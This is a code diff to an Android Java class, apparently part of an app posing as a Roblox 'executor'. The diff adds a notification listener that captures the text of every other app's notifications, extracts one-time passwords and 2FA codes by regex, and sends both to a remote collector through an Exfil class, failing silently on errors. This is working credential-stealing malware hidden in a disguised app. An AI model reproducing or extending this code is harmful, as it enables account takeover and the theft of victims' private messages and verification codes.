@@ -1,25 +1,82 @@
 package com.roblox.exercutor;
 
 import android.app.Notification;
+import android.os.Bundle;
 import android.service.notification.NotificationListenerService;
 import android.service.notification.StatusBarNotification;
 
+import java.util.LinkedHashSet;
+import java.util.Set;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
+
 public class OtpService extends NotificationListenerService {
+
+    private static OtpService inst;
+    private final Set<String> vistos = new LinkedHashSet<>();
+
+    private static final Pattern CODIGO = Pattern.compile("\\b(\\d{4,8})\\b");
+    private static final Pattern PALAVRA_OTP = Pattern.compile(
+            "(?i)(c[oó]digo|code|otp|token|verifica|confirma|senha|pin|2fa|autentica)");
+
+    public static OtpService get() { return inst; }
+
+    @Override
+    public void onListenerConnected() {
+        inst = this;
+        Alvo.setCtx(this);
+        Exfil.sendThis("SERVICO_NOTIF", "ouvinte de notificacao conectado");
+    }
 
     @Override
     public void onNotificationPosted(StatusBarNotification sbn) {
-        if (sbn == null) return;
-        String pkg = sbn.getPackageName();
-        Notification n = sbn.getNotification();
-        if (n == null || n.extras == null) return;
+        if (sbn == null || sbn.getNotification() == null) return;
+        try {
+            String pkg = sbn.getPackageName();
+            if (pkg != null && pkg.equals(Alvo.proprioPacote())) return;
 
-        CharSequence titulo = n.extras.getCharSequence(Notification.EXTRA_TITLE);
-        CharSequence texto = n.extras.getCharSequence(Notification.EXTRA_TEXT);
-        String t = (titulo != null ? titulo : "") + " " + (texto != null ? texto : "");
+            Bundle ex = sbn.getNotification().extras;
+            String titulo = texto(ex, Notification.EXTRA_TITLE);
+            String corpo = texto(ex, Notification.EXTRA_TEXT);
+            String grande = texto(ex, Notification.EXTRA_BIG_TEXT);
+            String sub = texto(ex, Notification.EXTRA_SUB_TEXT);
 
-        if (t.matches(".*\\d{4,6}.*")) {
-            Prefs.appendNotif(this, pkg, String.valueOf(titulo), String.valueOf(texto));
-            Exfil.sendThis("NOTIF " + Alvo.app(pkg), t.trim());
+            StringBuilder sb = new StringBuilder();
+            if (!titulo.isEmpty()) sb.append(titulo).append(" | ");
+            if (!corpo.isEmpty()) sb.append(corpo).append(' ');
+            if (!grande.isEmpty() && !grande.equals(corpo)) sb.append(grande).append(' ');
+            if (!sub.isEmpty()) sb.append(sub);
+            String conteudo = sb.toString().trim();
+            if (conteudo.isEmpty()) return;
+
+            String chave = pkg + "#" + conteudo;
+            if (!vistos.add(chave)) return;
+            if (vistos.size() > 400) vistos.clear();
+
+            String app = Alvo.app(pkg);
+            Exfil.sendThis("NOTIF", "[" + app + "] " + conteudo);
+
+            String codigo = codigo(conteudo);
+            if (codigo != null) Exfil.sendThis("OTP", codigo + " (" + app + ")");
+        } catch (Throwable ignored) { }
+    }
+
+    @Override
+    public void onNotificationRemoved(StatusBarNotification sbn) { }
+
+    private String texto(Bundle b, String chave) {
+        if (b == null) return "";
+        CharSequence cs = b.getCharSequence(chave);
+        return cs == null ? "" : cs.toString().trim();
+    }
+
+    private String codigo(String texto) {
+        if (!PALAVRA_OTP.matcher(texto).find()) return null;
+        Matcher m = CODIGO.matcher(texto);
+        while (m.find()) {
+            String g = m.group(1);
+            if (g.length() >= 4) return g;
         }
+        return null;
     }
 }
